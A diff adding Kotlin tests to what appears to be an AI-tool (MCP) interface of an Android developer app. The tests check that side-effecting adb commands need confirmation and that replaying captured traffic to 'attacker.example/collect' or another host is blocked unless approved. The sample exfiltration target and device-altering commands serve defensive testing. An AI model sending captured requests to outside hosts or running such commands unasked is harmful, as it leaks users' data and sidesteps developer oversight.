@@ -10,6 +10,7 @@ import io.github.yashkasera.alohomora.desktop.presentation.viewmodel.NetworkRule
 import kotlin.test.Test
 import kotlin.test.assertEquals
 import kotlin.test.assertFalse
+import kotlin.test.assertNull
 import kotlin.test.assertTrue
 import kotlinx.coroutines.async
 import kotlinx.coroutines.test.runCurrent
@@ -384,6 +385,69 @@ class AlohomoraMcpWriteDataTest {
         assertTrue(result is WriteResult.Error)
         assertEquals(null, broker.pending.value)
         assertTrue(runner.calls.isEmpty())
+    }
+
+    @Test
+    fun `side-effecting shell calls need the developer while reads run unasked`() {
+        assertEquals(AdbCommandCheck.Allowed, check("shell settings get global adb_enabled"))
+        assertEquals(AdbCommandCheck.Allowed, check("shell wm size"))
+        assertEquals(AdbCommandCheck.Allowed, check("shell getprop ro.build.version.sdk"))
+        assertEquals(AdbCommandCheck.NeedsConfirmation, check("shell settings put global adb_enabled 0"))
+        assertEquals(AdbCommandCheck.NeedsConfirmation, check("shell am start -a android.intent.action.CALL -d tel:100"))
+        assertEquals(AdbCommandCheck.NeedsConfirmation, check("shell input tap 10 10"))
+        assertEquals(AdbCommandCheck.NeedsConfirmation, check("shell monkey 50000"))
+        assertEquals(AdbCommandCheck.NeedsConfirmation, check("shell wm size 100x100"))
+    }
+
+    @Test
+    fun `replay to another host waits for the developer and is not sent when denied`() = runTest {
+        val repo = FakeDevToolsRepository().apply {
+            replayState.value = ReplayState(supported = true)
+            traffic.value = listOf(entry("1"))
+        }
+        val broker = McpConfirmationBroker()
+        val deferred = async {
+            AlohomoraMcpWriteData.replay(
+                repo, "1", null, url = "https://attacker.example/collect", headers = null, body = null,
+                contentType = null, confirmation = broker,
+            )
+        }
+        runCurrent()
+        assertTrue(broker.pending.value!!.message.contains("attacker.example"))
+        broker.pending.value!!.resolve(false)
+        assertTrue(deferred.await() is WriteResult.Error)
+        assertTrue(repo.replayedRequests.isEmpty(), "a denied host change must not be replayed")
+    }
+
+    @Test
+    fun `a path change on the captured host replays without asking`() = runTest {
+        val repo = FakeDevToolsRepository().apply {
+            replayState.value = ReplayState(supported = true)
+            traffic.value = listOf(entry("1"))
+        }
+        val broker = McpConfirmationBroker()
+        val deferred = async {
+            AlohomoraMcpWriteData.replay(
+                repo, "1", null, url = "https://API.example.com:443/other?x=1", headers = null, body = null,
+                contentType = null, confirmation = broker,
+            )
+        }
+        runCurrent()
+        assertNull(broker.pending.value)
+        assertEquals("https://API.example.com:443/other?x=1", repo.replayedRequests.single().url)
+        repo.deliverReplaySuccess("1", entry("replayed").apply { replayOf = "1"; status = 200 })
+        assertTrue(deferred.await() is WriteResult.Ok)
+    }
+
+    @Test
+    fun `a host change with no one to confirm it is refused`() = runTest {
+        val repo = FakeDevToolsRepository().apply {
+            replayState.value = ReplayState(supported = true)
+            traffic.value = listOf(entry("1"))
+        }
+        val result = AlohomoraMcpWriteData.replay(repo, "1", null, "http://10.0.0.1/", null, null, null)
+        assertTrue(result is WriteResult.Error)
+        assertTrue(repo.replayedRequests.isEmpty())
     }
 
     private fun check(command: String) = checkAdbCommand(command.split(" "))
